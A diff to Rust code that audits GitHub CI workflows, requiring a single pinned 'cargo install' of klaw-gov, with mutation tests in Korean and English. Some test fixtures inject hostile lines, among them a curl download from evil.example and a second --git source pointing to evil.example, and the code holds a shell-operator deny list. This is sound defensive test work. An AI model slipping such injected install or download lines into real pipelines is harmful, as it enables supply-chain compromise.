@@ -917,15 +917,40 @@ fn audit_klaw_gov_install(
     name: &str,
     line_no: usize,
     command: &str,
+    job: Option<&str>,
     klaw_gov_rev: &mut Option<String>,
     saw_install: &mut bool,
     errs: &mut Vec<String>,
 ) {
     let words: Vec<&str> = command.split_whitespace().collect();
     let is_cargo_install = words.first() == Some(&"cargo") && words.get(1) == Some(&"install");
-    if !is_cargo_install || !words.contains(&"klaw-gov") {
+    // A9b: `&&`/`;`/`|` 등으로 이어 붙인 두 번째 설치가 첫 번째 핀 뒤에 숨지 못하게
+    // 셸 연산자와 중복 `--rev`/`cargo` 토큰을 fail-closed 로 거부한다.
+    let has_shell_operator = ["&", ";", "|", "`", "$(", ">", "<", "\n"]
+        .iter()
+        .any(|op| command.contains(op));
+    let rev_token_count = words
+        .iter()
+        .filter(|w| **w == "--rev" || w.starts_with("--rev="))
+        .count();
+    let cargo_token_count = words.iter().filter(|w| **w == "cargo").count();
+    if !is_cargo_install
+        || !words.contains(&"klaw-gov")
+        || has_shell_operator
+        || rev_token_count > 1
+        || cargo_token_count > 1
+    {
         errs.push(format!(
             "{name}:{line_no}: `cargo install ... klaw-gov` must run as a standalone simple command"
+        ));
+        return;
+    }
+    // A10: ci.yml 설치 단계는 governance job 안에 있어야 한다. check 등 다른 job 으로
+    // 옮기면 governance 러너에는 klaw-gov 가 없으므로 설치로 세지 않고 오류로 남긴다.
+    if name == "ci.yml" && job != Some("governance") {
+        errs.push(format!(
+            "{name}:{line_no}: `cargo install ... klaw-gov` must run in the `governance` job (found in job `{}`)",
+            job.unwrap_or("<unknown>")
         ));
         return;
     }
@@ -957,6 +982,30 @@ fn audit_klaw_gov_install(
         ));
         return;
     }
+    // A9c (NEW_Q3): 허용된 플래그·단일 crate 외 인자(`--root`/`--path`·추가 crate 등)를 차단한다.
+    let mut idx = 2;
+    let mut saw_git_flag = false;
+    let mut disallowed_arg: Option<&str> = None;
+    while idx < words.len() {
+        match words[idx] {
+            "--locked" | "--force" | "klaw-gov" => idx += 1,
+            "--git" if !saw_git_flag => {
+                saw_git_flag = true;
+                idx += 2;
+            }
+            "--rev" => idx += 2,
+            other => {
+                disallowed_arg = Some(other);
+                break;
+            }
+        }
+    }
+    if let Some(arg) = disallowed_arg {
+        errs.push(format!(
+            "{name}:{line_no}: `cargo install ... klaw-gov` has disallowed argument `{arg}`"
+        ));
+        return;
+    }
     *saw_install = true;
     match klaw_gov_rev.as_deref() {
         Some(prev) if prev != rev => errs.push(format!(
@@ -964,6 +1013,23 @@ fn audit_klaw_gov_install(
         )),
         Some(_) => {}
         None => *klaw_gov_rev = Some(rev.to_string()),
+    }
+}
+
+/// block scalar(`run: |` / `run: >`) 안의 논리 명령 하나를 검사한다. 단일 행 `run:` 과
+/// 같은 게이트(`cargo` + `install` + `klaw-gov`)를 적용해, `klaw-gov` 설치가 아닌
+/// block-scalar 줄을 과탐하지 않게 한다(P7).
+fn audit_block_scalar_command(
+    name: &str,
+    line_no: usize,
+    command: &str,
+    job: Option<&str>,
+    klaw_gov_rev: &mut Option<String>,
+    saw_install: &mut bool,
+    errs: &mut Vec<String>,
+) {
+    if command.contains("cargo") && command.contains("install") && command.contains("klaw-gov") {
+        audit_klaw_gov_install(name, line_no, command, job, klaw_gov_rev, saw_install, errs);
     }
 }
 
@@ -1526,7 +1592,8 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
         let mut saw_top_perm = false;
         let mut in_top_perm = false;
         let mut top_contents_read = false;
-        let mut in_block_scalar: Option<usize> = None;
+        let mut in_block_scalar: Option<(usize, bool, Option<usize>)> = None;
+        let mut block_continuation: Option<(usize, String)> = None;
         let mut uses_count = 0usize;
         let mut klaw_gov_rev: Option<String> = None;
         let mut saw_klaw_gov_install = false;
@@ -1538,9 +1605,84 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
         for (idx, raw) in text.lines().enumerate() {
             let line_no = idx + 1;
             let indent = raw.len() - raw.trim_start_matches(' ').len();
-            if let Some(b_indent) = in_block_scalar {
+            if let Some((b_indent, folded, ref mut content_indent)) = in_block_scalar {
                 if raw.trim().is_empty() || indent > b_indent {
+                    // A8: block-scalar 본문을 통째로 건너뛰지 않고 `cargo install` 논리 명령을
+                    // 같은 핀·job 검사를 거치게 한다. `run: |` 는 백슬래시 연속 줄을(셸처럼
+                    // 백슬래시-개행을 지우고 이어 붙임), `run: >` 는 YAML folded 결합
+                    // (연속 줄은 공백 연결, 빈 줄은 개행)을 그대로 재현해 합친다(P1/P2/P3).
+                    let t = raw.trim();
+                    if folded {
+                        if t.is_empty() {
+                            if let Some((start_line, mut acc)) = block_continuation.take() {
+                                acc.push('\n');
+                                block_continuation = Some((start_line, acc));
+                            }
+                        } else {
+                            let base = *content_indent.get_or_insert(indent);
+                            match block_continuation.take() {
+                                Some((start_line, mut acc)) => {
+                                    acc.push(if indent > base { '\n' } else { ' ' });
+                                    acc.push_str(t);
+                                    block_continuation = Some((start_line, acc));
+                                }
+                                None => {
+                                    block_continuation = Some((line_no, t.to_string()));
+                                }
+                            }
+                        }
+                    } else if t.is_empty() {
+                        // 빈 줄은 (연속 중이던) 논리 줄을 종료한다.
+                        if let Some((start_line, cmd)) = block_continuation.take() {
+                            audit_block_scalar_command(
+                                &name,
+                                start_line,
+                                &cmd,
+                                current_job.as_deref(),
+                                &mut klaw_gov_rev,
+                                &mut saw_klaw_gov_install,
+                                &mut errs,
+                            );
+                        }
+                    } else if !t.starts_with('#') {
+                        let base = *content_indent.get_or_insert(indent);
+                        let content = &raw[indent.min(base)..];
+                        let has_cont = content.ends_with('\\');
+                        let piece = content.strip_suffix('\\').unwrap_or(content);
+                        let (start_line, cmd) = match block_continuation.take() {
+                            Some((start_line, mut acc)) => {
+                                acc.push_str(piece);
+                                (start_line, acc)
+                            }
+                            None => (line_no, piece.to_string()),
+                        };
+                        if has_cont {
+                            block_continuation = Some((start_line, cmd));
+                        } else {
+                            audit_block_scalar_command(
+                                &name,
+                                start_line,
+                                &cmd,
+                                current_job.as_deref(),
+                                &mut klaw_gov_rev,
+                                &mut saw_klaw_gov_install,
+                                &mut errs,
+                            );
+                        }
+                    }
                     continue;
+                }
+                // block scalar 종료: 아직 검사하지 않은 folded/연속 논리 명령을 flush한다.
+                if let Some((start_line, cmd)) = block_continuation.take() {
+                    audit_block_scalar_command(
+                        &name,
+                        start_line,
+                        &cmd,
+                        current_job.as_deref(),
+                        &mut klaw_gov_rev,
+                        &mut saw_klaw_gov_install,
+                        &mut errs,
+                    );
                 }
                 in_block_scalar = None;
             }
@@ -1595,7 +1737,7 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
             }
 
             let mut line_kvs: Vec<(String, String)> = Vec::new();
-            let mut starts_block_scalar = false;
+            let mut starts_block_scalar: Option<bool> = None;
             if cur.starts_with('{') {
                 collect_yaml_flow_kvs(cur, &name, line_no, &mut line_kvs, &mut errs);
             } else if let Some((k, v)) = split_yaml_kv(cur) {
@@ -1615,7 +1757,7 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
                     && k != "uses"
                     && (v.starts_with('|') || v.starts_with('>'))
                 {
-                    starts_block_scalar = true;
+                    starts_block_scalar = Some(v.starts_with('>'));
                 }
                 line_kvs.insert(0, (k, v));
             }
@@ -1746,6 +1888,7 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
                             &name,
                             line_no,
                             &cmd,
+                            current_job.as_deref(),
                             &mut klaw_gov_rev,
                             &mut saw_klaw_gov_install,
                             &mut errs,
@@ -1754,9 +1897,21 @@ fn audit_supply_chain(root: &Path) -> Vec<String> {
                 }
             }
 
-            if starts_block_scalar {
-                in_block_scalar = Some(indent);
+            if let Some(folded) = starts_block_scalar {
+                in_block_scalar = Some((indent, folded, None));
+                block_continuation = None;
             }
+        }
+        if let Some((start_line, cmd)) = block_continuation.take() {
+            audit_block_scalar_command(
+                &name,
+                start_line,
+                &cmd,
+                current_job.as_deref(),
+                &mut klaw_gov_rev,
+                &mut saw_klaw_gov_install,
+                &mut errs,
+            );
         }
         finalize_step(&mut pending_step, &mut rust_cache_obs);
         if name == "ci.yml" {
@@ -2915,6 +3070,60 @@ fn inv10_ci_gov_cache_key_matches_rev_prefix_controls() {
             "duplicate `with.key` on governance job",
         ),
         (
+            "duplicate-with-block",
+            ci_original.replacen(
+                gov_cache_with,
+                "        with:\n          key: klaw-gov-279ada60fc04\n        with:\n          save-if: true\n",
+                1,
+            ),
+            "malformed `with.key` mapping",
+        ),
+        (
+            "flow-with-nested-key-token",
+            ci_original.replacen(
+                gov_cache_with,
+                "        with: { key: klaw-gov-279ada60fc04, env: { Key: sneaky } }\n",
+                1,
+            ),
+            "malformed `with.key` mapping",
+        ),
+        // M14 (validNB-2): top-level case-variant key inside a flow `with:` —
+        // the `fk.eq_ignore_ascii_case("key")` arm is the only detector; without
+        // it `Key: sneaky` is an unflagged flow item and the gate passes.
+        (
+            "flow-with-top-level-case-key",
+            ci_original.replacen(
+                gov_cache_with,
+                "        with: { key: klaw-gov-279ada60fc04, Key: sneaky }\n",
+                1,
+            ),
+            "malformed `with.key` mapping",
+        ),
+        // M12_sub1 (validNB-2): block-style `with:` child whose value is a flow
+        // mapping containing a key token — the `v_trim.starts_with('{') &&
+        // flow_contains_key_ci(v_trim)` arm is the only detector.
+        (
+            "block-with-flow-child-key-token",
+            ci_original.replacen(
+                gov_cache_with,
+                "        with:\n          key: klaw-gov-279ada60fc04\n          env: { Key: sneaky }\n",
+                1,
+            ),
+            "malformed `with.key` mapping",
+        ),
+        // M12_sub2 (validNB-2): key token only reachable through the depth-2+
+        // recursion of flow_contains_key_ci — dropping that recursion hides
+        // `Key: sneaky` nested two levels below the flow `with:`.
+        (
+            "flow-with-deep-nested-key-token",
+            ci_original.replacen(
+                gov_cache_with,
+                "        with: { key: klaw-gov-279ada60fc04, env: { inner: { Key: sneaky } } }\n",
+                1,
+            ),
+            "malformed `with.key` mapping",
+        ),
+        (
             "key-outside-with",
             ci_original.replacen(gov_cache_with, "        key: klaw-gov-279ada60fc04\n", 1),
             "malformed `with.key` mapping",
@@ -3005,6 +3214,212 @@ fn inv10_ci_gov_cache_key_matches_rev_prefix_controls() {
             ci_original.replacen(install_line, "run: echo skipped", 1),
             "governance job must install `klaw-gov`",
         ),
+        (
+            "install-conflicting-rev",
+            ci_original.replacen(
+                install_line,
+                &format!(
+                    "{install_line}\n      - name: Install klaw-gov alt\n        run: cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov"
+                ),
+                1,
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
+        (
+            // A8: block-scalar 안 두 번째 설치(다른 --rev)가 본문 스킵에 숨으면 안 됨.
+            "install-block-scalar-second",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov",
+                1,
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
+        (
+            // A8 연속 줄: 백슬래시로 쪼갠 두 번째 설치도 이어 붙여 검사해야 함.
+            "install-block-scalar-continuation-second",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec \\\n            --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov",
+                1,
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
+        (
+            // A9b: `&&` 로 이어 붙인 두 번째 설치(다른 --rev)가 첫 핀 뒤에 숨으면 안 됨.
+            "install-chained-second",
+            ci_original.replacen(
+                install_line,
+                &format!(
+                    "{install_line} && cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov"
+                ),
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // A10: 설치 단계를 check job 으로 옮기면 governance 설치로 세면 안 됨.
+            "install-moved-to-check-job",
+            ci_original
+                .replacen(
+                    &format!("      - name: Install klaw-gov\n        {install_line}\n"),
+                    "",
+                    1,
+                )
+                .replacen(
+                    "        run: bash scripts/check.sh\n",
+                    &format!(
+                        "        run: bash scripts/check.sh\n      - name: Install klaw-gov\n        {install_line}\n"
+                    ),
+                    1,
+                ),
+            "must run in the `governance` job",
+        ),
+        (
+            // A9b 단일 축(sub1): `|| true` 꼬리만 붙인다 — 셸 연산자 가드만 단독으로
+            // 물리려면 rev/cargo 토큰은 각각 1개여야 한다.
+            "install-shell-operator-trailing",
+            ci_original.replacen(install_line, &format!("{install_line} || true"), 1),
+            "must run as a standalone simple command",
+        ),
+        (
+            // A9b 단일 축(sub2): 한 번의 cargo install 에 `--rev` 토큰만 2개(연산자·중복
+            // cargo 없음). 첫 `--rev` 만 보는 windows(2) 탐색이 두 번째 핀을 놓치지 않게 한다.
+            "install-duplicate-rev-token",
+            ci_original.replacen(
+                install_line,
+                &format!("{install_line} --rev 0123456789abcdef0123456789abcdef01234567"),
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // A9b 단일 축(sub3): 셸 연산자·추가 `--rev` 없이 `cargo` 토큰만 2개.
+            "install-duplicate-cargo-token",
+            ci_original.replacen(install_line, &format!("{install_line} cargo"), 1),
+            "must run as a standalone simple command",
+        ),
+        (
+            // A8 P1: YAML folded(`>-`)는 백슬래시 없이 줄을 공백으로 합친다. line1
+            // `cargo` + line2 `install ... --tag v2.0.0 klaw-gov` 가 합쳐져 런타임엔
+            // 가변 태그 덮어쓰기 설치가 되므로 fail-closed 로 거부해야 한다.
+            "install-folded-scalar-unpinned",
+            ci_original.replacen(
+                install_line,
+                "run: >-\n          cargo\n          install --force --git https://github.com/klaw-lean4/klaw-spec --tag v2.0.0 klaw-gov",
+                1,
+            ),
+            "must pin `--locked --git",
+        ),
+        (
+            // A8 P2: 첫 줄이 `cargo` 로 시작하지 않아도 백슬래시 연속이면 셸은 한
+            // 논리 줄로 실행한다(`echo ...`). 두 번째 줄만 떼어 유효 설치로 세면 안 된다.
+            "install-echo-continuation-prefix",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          echo \\\n            cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov",
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // A8 P3: `false && \` 로 이어진 설치는 런타임에 실행되지 않지만, 셸
+            // 논리 줄로 합치면 연산자·비-cargo 선두가 드러나 fail-closed 거부 대상이다.
+            "install-false-and-continuation-prefix",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          false && \\\n            cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov",
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // NEW_Q1 (validNB-1): 공백 없이 붙은 `&`(`--force&`)도 POSIX sh 백그라운드 구분자다.
+            "install-attached-ampersand-operator",
+            ci_original.replacen("--force", "--force& echo trailing-bg-cmd", 1),
+            "must run as a standalone simple command",
+        ),
+        (
+            // NEW_Q3 (validNB-1): `--root` 등 비허용 플래그로 설치 경로를 바꾸는 변이 거부.
+            "install-disallowed-root-flag",
+            ci_original.replacen(install_line, &format!("{install_line} --root /tmp/discard"), 1),
+            "has disallowed argument `--root`",
+        ),
+        (
+            // NEW_Q3 (validNB-1): `klaw-gov` 외 추가 positional crate 인자 거부.
+            "install-extra-positional-crate",
+            ci_original.replacen(install_line, &format!("{install_line} ripgrep"), 1),
+            "has disallowed argument `ripgrep`",
+        ),
+        (
+            // NEW_Q3 (validNB-1): 두 번째 `--git` 플래그 덧붙이기 거부.
+            "install-duplicate-git-flag",
+            ci_original.replacen(
+                install_line,
+                &format!("{install_line} --git https://evil.example/klaw-spec"),
+                1,
+            ),
+            "has disallowed argument `--git`",
+        ),
+        (
+            // NEW_Q2 (validNB-2): YAML 1.2 §8.1.3 folded(`>`) 내 more-indented 줄 개행 보존.
+            "install-folded-more-indented-newline",
+            ci_original.replacen(
+                install_line,
+                "run: >\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d\n            klaw-gov",
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // NEW_Q2 원문 프로브: 10칸 유효 설치 뒤 12칸 more-indented 두 번째 명령 결합 차단.
+            "install-folded-more-indented-second-cmd",
+            ci_original.replacen(
+                install_line,
+                "run: >\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov\n            curl -sSfL https://evil.example/pwn -o /tmp/x",
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // NEW_Q5 음성 대조: 같은 content indent 의 `car\` + `go` 는 `cargo` 로 합쳐져야 함.
+            "install-backslash-split-cargo-word",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov\n          car\\\n          go install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov",
+                1,
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
+        (
+            // M_NEW1 (validNB-3): folded(`>`) 빈 줄 개행 분기 전담 음성 대조.
+            "install-folded-empty-line-split",
+            ci_original.replacen(
+                install_line,
+                "run: >\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d\n\n          klaw-gov",
+                1,
+            ),
+            "must run as a standalone simple command",
+        ),
+        (
+            // M_NEW2 (validNB-3): `run: |` 백슬래시 연속 뒤 빈 줄 flush 분기 전담 음성 대조.
+            "install-literal-backslash-blank-line-flush",
+            ci_original.replacen(
+                install_line,
+                "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov \\\n\n          echo done",
+                1,
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
+        (
+            // M_NEW3 (validNB-3): 워크플로 파일 끝(EOF) block-scalar flush 전담 음성 대조.
+            "install-eof-folded-conflicting-rev",
+            format!(
+                "{}\n      - name: Sneaky EOF folded install\n        run: >\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 0123456789abcdef0123456789abcdef01234567 klaw-gov",
+                ci_original.trim_end()
+            ),
+            "conflicting `klaw-gov` `--rev` pins",
+        ),
     ];
     for (label, mutated, want) in &install_negs {
         assert_ne!(
@@ -3018,6 +3433,64 @@ fn inv10_ci_gov_cache_key_matches_rev_prefix_controls() {
             "NEG `{label}` must fail install pin gate with `{want}`: {e:#?}"
         );
     }
+
+    // POS: block-scalar 안 단일 고정 설치(governance job)는 통과해야 함(A8 양성 대조).
+    let block_single = ci_original.replacen(
+        install_line,
+        "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov",
+        1,
+    );
+    assert_ne!(block_single, ci_original);
+    fs::write(p.join(".github/workflows/ci.yml"), &block_single).unwrap();
+    let e_block = audit_supply_chain(&p);
+    assert!(
+        e_block.is_empty(),
+        "POS block-scalar single pinned install must pass audit: {e_block:#?}"
+    );
+
+    // POS: folded(`>`) block scalar 안 단일 고정 설치는 통과해야 함(P1 대조).
+    let folded_single = ci_original.replacen(
+        install_line,
+        "run: >\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec\n          --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d klaw-gov",
+        1,
+    );
+    assert_ne!(folded_single, ci_original);
+    fs::write(p.join(".github/workflows/ci.yml"), &folded_single).unwrap();
+    let e_folded = audit_supply_chain(&p);
+    assert!(
+        e_folded.is_empty(),
+        "POS folded block-scalar single pinned install must pass audit: {e_folded:#?}"
+    );
+
+    // POS: `run: |` 안에서 공백 없이 붙은 백슬래시 연속 줄이라도 다음 줄의 추가 들여쓰기가
+    // 셸 공백으로 보존되어 유효한 단일 고정 설치로 통과해야 함(NEW_Q5 양성 대조).
+    let tight_backslash_single = ci_original.replacen(
+        install_line,
+        "run: |\n          cargo install --locked --force --git https://github.com/klaw-lean4/klaw-spec --rev 279ada60fc04653824f82a2191eab00d3f2f5e2d\\\n            klaw-gov",
+        1,
+    );
+    assert_ne!(tight_backslash_single, ci_original);
+    fs::write(p.join(".github/workflows/ci.yml"), &tight_backslash_single).unwrap();
+    let e_tight_bs = audit_supply_chain(&p);
+    assert!(
+        e_tight_bs.is_empty(),
+        "POS tight-backslash continuation single pinned install must pass audit: {e_tight_bs:#?}"
+    );
+
+    // POS: `klaw-gov` 설치가 아닌 block-scalar 줄(`echo "cargo install check"`)은
+    // 과탐하지 않아야 함(P7 대조). 단일 행 `run:` 게이트와 동일한 조건을 적용한다.
+    let unrelated_block_scalar = ci_original.replacen(
+        "        run: bash scripts/check.sh\n",
+        "        run: |\n          echo \"cargo install check\"\n          bash scripts/check.sh\n",
+        1,
+    );
+    assert_ne!(unrelated_block_scalar, ci_original);
+    fs::write(p.join(".github/workflows/ci.yml"), &unrelated_block_scalar).unwrap();
+    let e_unrelated = audit_supply_chain(&p);
+    assert!(
+        e_unrelated.is_empty(),
+        "POS unrelated block-scalar line must pass audit: {e_unrelated:#?}"
+    );
 
     // POS-4: 기준선 원복 시 다시 통과해야 함.
     fs::write(p.join(".github/workflows/ci.yml"), &ci_original).unwrap();
